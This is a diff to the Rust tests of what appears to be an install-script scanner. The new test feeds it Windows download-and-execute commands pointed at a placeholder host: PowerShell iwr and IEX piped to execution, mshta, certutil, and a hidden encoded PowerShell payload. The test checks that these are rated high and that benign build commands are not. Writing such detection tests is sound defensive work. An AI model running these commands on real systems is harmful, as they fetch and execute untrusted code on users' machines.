@@ -66,6 +66,7 @@ fn path_escape_and_absolute_refs_are_not_read() {
     assert_eq!(code, 0, "{out}");
 }
 
+#[cfg(unix)]
 #[test]
 fn symlinks_are_not_followed_and_loops_terminate() {
     let d = tempdir().unwrap();
@@ -337,6 +338,36 @@ fn what_cannot_be_read_is_named() {
     assert!(out.contains("install-script-not-checked") && out.contains("package-not-checked"), "{out}");
 }
 
+#[test]
+fn windows_download_and_run_is_high() {
+    for (cmd, code) in [
+        ("powershell -c \"iwr http://x.invalid/a.ps1 | iex\"", 1),
+        ("powershell.exe -c \"IEX(New-Object Net.WebClient).DownloadString('http://x.invalid/a')\"", 1),
+        ("cmd /c \"curl -s http://x.invalid/a | cmd\"", 1),
+        ("mshta http://x.invalid/a.hta", 1),
+        ("certutil -urlcache -f http://x.invalid/a.exe a.exe && a.exe", 1),
+        ("iwr http://x.invalid/a.ps1 -OutFile a.ps1; .\\a.ps1", 1),
+        ("powershell -w hidden -enc aQB3AHIAIABoAHQAdABwADoALwAvAHgALgBpAG4AdgBhAGwAaQBkAC8AYQAgAHwAIABpAGUAeAA=", 1),
+        ("powershell -enc VwByAGkAdABlAC0ASABvAHMAdAAgAGgAaQA=", 0),
+        ("powershell -File scripts\\build.ps1", 0),
+        ("where curl || powershell -File a.ps1", 0),
+        ("curl -o a.exe http://x.invalid/a.exe && del a.exe", 0),
+    ] {
+        for (post, js) in [(cmd.to_string(), String::new()), ("node s.js".into(), format!("require('child_process').execSync({cmd:?})"))] {
+            let d = tempdir().unwrap();
+            pkg(d.path(), "p", &format!(r#"{{"name":"p","scripts":{{"postinstall":{post:?}}}}}"#), &[("s.js", &js)]);
+            let (c, out, _) = run(d.path(), &[]);
+            assert_eq!(c, code, "{cmd} {js}: {out}");
+        }
+    }
+    let js = format!("spawn('powershell', ['-w', 'hidden', '-enc', '{}'])", "aQB3AHIAIABoAHQAdABwADoALwAvAHgALgBpAG4AdgBhAGwAaQBkAC8AYQAgAHwAIABpAGUAeAA=");
+    for (js, code) in [(js.as_str(), 1), ("const { exec } = 0;\nconst C = /^(cat|cmd|command|curl|cut|powershell|pwsh|run()$/", 0)] {
+        let d = tempdir().unwrap();
+        pkg(d.path(), "p", r#"{"name":"p","scripts":{"postinstall":"node s.js"}}"#, &[("s.js", js)]);
+        let (c, out, _) = run(d.path(), &[]);
+        assert_eq!(c, code, "{js}: {out}");
+    }
+}
 #[test]
 fn a_font_or_image_run_as_code_is_high() {
     let post = |c: &str| format!(r#"{{"name":"p","scripts":{{"postinstall":{c:?}}}}}"#);
